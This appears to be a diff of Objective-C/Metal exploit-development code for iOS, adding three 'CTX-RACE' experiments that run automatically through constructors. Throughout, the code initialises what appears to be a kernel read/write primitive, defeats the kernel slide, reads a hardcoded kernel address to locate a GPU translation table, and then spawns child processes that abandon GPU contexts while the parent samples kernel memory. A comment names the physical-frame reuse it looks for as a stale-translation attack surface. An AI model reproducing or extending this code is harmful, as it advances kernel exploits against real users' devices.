+            PLog(@"CTX_RACE9 done");
+            UATWriteReport(@"ctx_race9.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(111)))
+static void CtxRace9Ctor(void){ CtxRace9Entry(); }
+
+
+// ============================================================================
+// CTX-RACE10: catch ep11 REMOVE by task death, tight-sampling the real TTBAT
+//   race9: ctx[8] valid 0->1 on shader commit (ep10 SET observed), but ARC
+//   teardown of device/queue left it valid=1 for 240ms (no REMOVE).
+//   slop27 01d2f755: ctx release only via explicit REMOVE ioctl; taskDied runs
+//   0xBEE2 FREE_ALL_PAGE_TABLES; death-with-live-ctx asserts ctx_id==0xFFFF.
+//   This run: child owns the ctx, parent tight-samples that slot across child
+//   exit. Every transition is flushed to disk so a panic still leaves data.
+//   Launch with env CTX_RACE10=1.
+// ============================================================================
+static void CtxRace10Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i) if (strcmp(argv[i], "--ctx-race10") == 0) hit = YES;
+    if (!hit && getenv("CTX_RACE10") != NULL) hit = YES;
+    if (!hit) return;
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"CTX_RACE10 begin pid=%d", getpid());
+            UATWriteReport(@"ctx_race10.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            BOOL sess = (krw_kread_bulk_session_begin() == 0);
+            uint64_t TTBAT = 0;
+            krw_kreadbuf(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+            PLog(@"KRW ready slide=%#llx sess=%d TTBAT=%#llx", slide, sess, TTBAT);
+            if (!TTBAT) { PLog(@"TTBAT null"); exit(2); }
+
+            uint64_t base[128]; memset(base,0,sizeof base);
+            for (int i=0;i<128;++i) krw_kreadbuf(TTBAT+(uint64_t)i*8,&base[i],8);
+            int baseValid=0; for (int c=0;c<64;++c) if (base[c*2]&1) baseValid++;
+            PLog(@"baseline valid ctx slots=%d", baseValid);
+
+            int toChild[2], toParent[2];
+            if (pipe(toChild)||pipe(toParent)) { PLog(@"pipe fail"); exit(2); }
+            pid_t kid = fork();
+            if (kid == 0) {
+                // ---- child: own a GPU context, then die ----
+                close(toChild[1]); close(toParent[0]);
+                @autoreleasepool {
+                    id<MTLDevice> d = MTLCreateSystemDefaultDevice();
+                    id<MTLCommandQueue> q = [d newCommandQueue];
+                    NSError *e=nil;
+                    NSString *s=@"#include <metal_stdlib>\nusing namespace metal;\n"
+                      "kernel void k(device uint* o[[buffer(0)]], uint g[[thread_position_in_grid]]){\n"
+                      "  uint a=0; for(uint i=0;i<300000;++i){a+=i*g;} o[g]=a; }\n";
+                    id<MTLLibrary> l=[d newLibraryWithSource:s options:nil error:&e];
+                    id<MTLComputePipelineState> p=[d newComputePipelineStateWithFunction:[l newFunctionWithName:@"k"] error:&e];
+                    id<MTLBuffer> b=[d newBufferWithLength:256 options:MTLResourceStorageModeShared];
+                    id<MTLCommandBuffer> cb=[q commandBuffer];
+                    id<MTLComputeCommandEncoder> en=[cb computeCommandEncoder];
+                    [en setComputePipelineState:p];
+                    [en setBuffer:b offset:0 atIndex:0];
+                    [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                    [en endEncoding]; [cb commit]; [cb waitUntilCompleted];
+                    char r='R'; write(toParent[1],&r,1);
+                    char g=0; read(toChild[0],&g,1);   // wait for parent's go
+                    // die holding the context live (no ARC teardown of device)
+                    _exit(0);
+                }
+                _exit(0);
+            }
+            // ---- parent ----
+            close(toChild[0]); close(toParent[1]);
+            char r=0; read(toParent[0],&r,1);
+            PLog(@"child committed, scanning for new valid slot");
+            uint64_t now[128]; memset(now,0,sizeof now);
+            for (int i=0;i<128;++i) krw_kreadbuf(TTBAT+(uint64_t)i*8,&now[i],8);
+            int watch[16]; int nWatch=0;
+            for (int c=0;c<64 && nWatch<16;++c) {
+                if ((now[c*2]&1) && !(base[c*2]&1)) {
+                    watch[nWatch++]=c;
+                    PLog(@"NEW VALID ctx[%d] d0=%016llx d1=%016llx", c, now[c*2], now[c*2+1]);
+                }
+            }
+            if (!nWatch) {
+                // child reused an existing live slot -> watch ALL currently-valid slots
+                PLog(@"no NEW slot; child reused existing ctx. Watching ALL valid slots:");
+                for (int c=0;c<64 && nWatch<16;++c) {
+                    if (now[c*2]&1) {
+                        watch[nWatch++]=c;
+                        PLog(@"  watch ctx[%d] d0=%016llx d1=%016llx", c, now[c*2], now[c*2+1]);
+                    }
+                }
+            }
+            UATWriteReport(@"ctx_race10.log");
+
+            uint64_t prev[16]; for (int i=0;i<nWatch;++i) prev[i]=now[watch[i]*2];
+            PLog(@"sending GO, child will _exit holding ctx");
+            UATWriteReport(@"ctx_race10.log");
+            char g='G'; write(toChild[1],&g,1);
+
+            uint64_t t0=mach_absolute_time();
+            mach_timebase_info_data_t tb; mach_timebase_info(&tb);
+            int transitions=0;
+            // tight sample for ~4 seconds
+            while (1) {
+                uint64_t el=(mach_absolute_time()-t0)*tb.numer/tb.denom/1000000;
+                if (el>4000) break;
+                for (int i=0;i<nWatch;++i) {
+                    uint64_t d0=0,d1=0;
+                    krw_kreadbuf(TTBAT+(uint64_t)watch[i]*16,&d0,8);
+                    krw_kreadbuf(TTBAT+(uint64_t)watch[i]*16+8,&d1,8);
+                    if (d0!=prev[i]) {
+                        PLog(@"** t+%llums ctx[%d] d0 %016llx -> %016llx (valid %llu->%llu) d1=%016llx",
+                             el, watch[i], prev[i], d0, prev[i]&1, d0&1, d1);
+                        prev[i]=d0; transitions++;
+                        UATWriteReport(@"ctx_race10.log");
+                    }
+                }
+            }
+            int ws=0; pid_t w=waitpid(kid,&ws,WNOHANG);
+            PLog(@"transitions=%d child_wait=%d status=%#x", transitions, (int)w, ws);
+            for (int i=0;i<nWatch;++i) {
+                uint64_t d0=0,d1=0;
+                krw_kreadbuf(TTBAT+(uint64_t)watch[i]*16,&d0,8);
+                krw_kreadbuf(TTBAT+(uint64_t)watch[i]*16+8,&d1,8);
+                PLog(@"final ctx[%d] d0=%016llx d1=%016llx valid=%llu", watch[i],d0,d1,d0&1);
+            }
+            PLog(@"CTX_RACE10 done");
+            UATWriteReport(@"ctx_race10.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(112)))
+static void CtxRace10Ctor(void){ CtxRace10Entry(); }
+
+
+// ============================================================================
+// CTX-RACE11: window measurement via posix_spawn generations
+//   race9/10 established: ep10 SET on shader commit, ep11 REMOVE on process
+//   exit (phys frame preserved, ctx field + valid cleared).
+//   fork+Metal failed (Mach port inheritance) -> use posix_spawn instead.
+//   Each generation: child owns a ctx, parent records (slot, phys d0, phys d1)
+//   at SET, then tight-samples across child exit to time the REMOVE and check
+//   whether a later generation REUSES the same physical frame.
+//   Frame reuse across generations = the stale-translation attack surface.
+//   Launch with env CTX_RACE11=1.
+// ============================================================================
+#import <spawn.h>
+#import <mach-o/dyld.h>
+extern char **environ;
+
+static NSString* CR11MarkerPath(void){
+    return [NSString stringWithFormat:@"%@/Documents/cr11_ready.txt", NSHomeDirectory()];
+}
+
+static void CtxRace11Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+
+    // ---------- child role ----------
+    if (getenv("CTX_RACE11_CHILD") != NULL) {
+        @autoreleasepool {
+            id<MTLDevice> d = MTLCreateSystemDefaultDevice();
+            if (!d) { _exit(11); }
+            id<MTLCommandQueue> q = [d newCommandQueue];
+            NSError *e = nil;
+            NSString *s = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void k(device uint* o[[buffer(0)]], uint g[[thread_position_in_grid]]){\n"
+              "  uint a=0; for(uint i=0;i<300000;++i){a+=i*g;} o[g]=a; }\n";
+            id<MTLLibrary> l = [d newLibraryWithSource:s options:nil error:&e];
+            if (!l) _exit(12);
+            id<MTLComputePipelineState> p =
+              [d newComputePipelineStateWithFunction:[l newFunctionWithName:@"k"] error:&e];
+            if (!p) _exit(13);
+            id<MTLBuffer> b = [d newBufferWithLength:4096 options:MTLResourceStorageModeShared];
+            if (!b) _exit(14);
+            // stamp magic so the frame content is identifiable
+            uint32_t *w = (uint32_t*)b.contents;
+            for (int i=0;i<1024;++i) w[i] = 0xC0FFEE00u | (uint32_t)(i & 0xff);
+            id<MTLCommandBuffer> cb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+            [en setComputePipelineState:p];
+            [en setBuffer:b offset:0 atIndex:0];
+            [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+            [en endEncoding]; [cb commit]; [cb waitUntilCompleted];
+            [@"ready" writeToFile:CR11MarkerPath() atomically:YES
+                        encoding:NSUTF8StringEncoding error:nil];
+            // hold the ctx live, then die without ARC teardown of the device
+            usleep(400000);
+            _exit(0);
+        }
+        _exit(0);
+    }
+
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i) if (strcmp(argv[i], "--ctx-race11") == 0) hit = YES;
+    if (!hit && getenv("CTX_RACE11") != NULL) hit = YES;
+    if (!hit) return;
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"CTX_RACE11 begin pid=%d", getpid());
+            UATWriteReport(@"ctx_race11.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            BOOL sess = (krw_kread_bulk_session_begin() == 0);
+            uint64_t TTBAT = 0;
+            krw_kreadbuf(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+            PLog(@"KRW ready slide=%#llx sess=%d TTBAT=%#llx", slide, sess, TTBAT);
+            if (!TTBAT) exit(2);
+
+            char exe[4096]; uint32_t exesz = sizeof exe;
+            if (_NSGetExecutablePath(exe, &exesz) != 0) { PLog(@"exe path fail"); exit(2); }
+            PLog(@"child exe=%s", exe);
+
+            mach_timebase_info_data_t tb; mach_timebase_info(&tb);
+            uint64_t histPhys[32]; int nHist = 0;
+            int reuseEvents = 0;
+
+            for (int gen = 0; gen < 8; ++gen) {
+                [[NSFileManager defaultManager] removeItemAtPath:CR11MarkerPath() error:nil];
+                uint64_t before[128]; memset(before,0,sizeof before);
+                for (int i=0;i<128;++i) krw_kreadbuf(TTBAT+(uint64_t)i*8,&before[i],8);
+
+                // build envp = environ + child flag
+                int nenv=0; while (environ[nenv]) nenv++;
+                char **envp = calloc((size_t)nenv+2, sizeof(char*));
+                for (int i=0;i<nenv;++i) envp[i]=environ[i];
+                envp[nenv] = (char*)"CTX_RACE11_CHILD=1";
+                envp[nenv+1] = NULL;
+                char *av[] = { exe, NULL };
+                pid_t kid = 0;
+                int rc = posix_spawn(&kid, exe, NULL, NULL, av, envp);
+                free(envp);
+                if (rc != 0) { PLog(@"gen%d spawn fail rc=%d", gen, rc); break; }
+                PLog(@"gen%d spawned pid=%d", gen, kid);
+
+                // wait for child ready marker (max 6s)
+                uint64_t t0=mach_absolute_time(); BOOL ready=NO;
+                while (1) {
+                    uint64_t el=(mach_absolute_time()-t0)*tb.numer/tb.denom/1000000;
+                    if (el>6000) break;
+                    if ([[NSFileManager defaultManager] fileExistsAtPath:CR11MarkerPath()]) { ready=YES; break; }
+                    usleep(2000);
+                }
+                if (!ready) { PLog(@"gen%d child never ready", gen); int ws; waitpid(kid,&ws,0); continue; }
+
+                // find the newly-valid slot = ep10 SET
+                uint64_t now[128]; memset(now,0,sizeof now);
+                for (int i=0;i<128;++i) krw_kreadbuf(TTBAT+(uint64_t)i*8,&now[i],8);
+                int slot=-1;
+                for (int c=0;c<64;++c)
+                    if ((now[c*2]&1) && !(before[c*2]&1)) { slot=c; break; }
+                if (slot<0) { PLog(@"gen%d no new valid slot", gen); int ws; waitpid(kid,&ws,0); continue; }
+                uint64_t d0=now[slot*2], d1=now[slot*2+1];
+                uint64_t phys0=d0 & 0x3FFFFFFC000ULL, phys1=d1 & 0x3FFFFFFC000ULL;
+                PLog(@"gen%d SET ctx[%d] d0=%016llx d1=%016llx phys0=%#llx phys1=%#llx",
+                     gen, slot, d0, d1, phys0, phys1);
+                // frame reuse check
+                for (int h=0;h<nHist;++h)
+                    if (histPhys[h]==phys0 || histPhys[h]==phys1) {
+                        reuseEvents++;
+                        PLog(@"  ** FRAME REUSE gen%d phys %#llx seen before (hist idx %d)", gen, phys0, h);
+                    }
+                if (nHist<32) { histPhys[nHist++]=phys0; }
+                if (nHist<32) { histPhys[nHist++]=phys1; }
+                UATWriteReport(@"ctx_race11.log");
+
+                // tight-sample across child death: time the REMOVE
+                uint64_t tExitWatch=mach_absolute_time();
+                uint64_t prev=d0; int removed=0; uint64_t removeMs=0;
+                while (1) {
+                    uint64_t el=(mach_absolute_time()-tExitWatch)*tb.numer/tb.denom/1000000;
+                    if (el>3000) break;
+                    uint64_t c0=0,c1=0;
+                    krw_kreadbuf(TTBAT+(uint64_t)slot*16,&c0,8);
+                    krw_kreadbuf(TTBAT+(uint64_t)slot*16+8,&c1,8);
+                    if (c0!=prev) {
+                        PLog(@"gen%d t+%llums ctx[%d] %016llx -> %016llx valid %llu->%llu d1=%016llx",
+                             gen, el, slot, prev, c0, prev&1, c0&1, c1);
+                        if (!(c0&1) && (prev&1)) { removed=1; removeMs=el;
+                            PLog(@"  ** REMOVE observed gen%d at t+%llums phys preserved=%#llx",
+                                 gen, el, c0 & 0x3FFFFFFC000ULL); }
+                        prev=c0;
+                        UATWriteReport(@"ctx_race11.log");
+                    }
+                    if (removed) break;
+                }
+                int ws=0; waitpid(kid,&ws,0);
+                PLog(@"gen%d done removed=%d removeMs=%llu childStatus=%#x", gen, removed, removeMs, ws);
+                UATWriteReport(@"ctx_race11.log");
+            }
+            PLog(@"CTX_RACE11 summary: generations=8 frameReuseEvents=%d", reuseEvents);
+            PLog(@"CTX_RACE11 done");
+            UATWriteReport(@"ctx_race11.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(113)))
+static void CtxRace11Ctor(void){ CtxRace11Entry(); }
